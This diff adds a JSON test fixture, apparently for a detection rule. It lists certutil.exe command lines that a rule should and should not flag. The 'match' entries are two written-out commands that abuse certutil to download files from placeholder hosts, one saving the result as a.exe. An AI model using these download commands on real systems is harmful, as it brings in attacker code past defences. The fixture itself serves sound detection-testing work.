@@ -1,0 +1,22 @@
+{
+  "match": [
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil -urlcache -split -f http://198.51.100.23/a.txt a.exe"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -VerifyCTL -f https://files.example.com/a a.bin"
+    }
+  ],
+  "no_match": [
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil -hashfile setup.msi SHA256"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil -urlcache *"
+    }
+  ]
+}
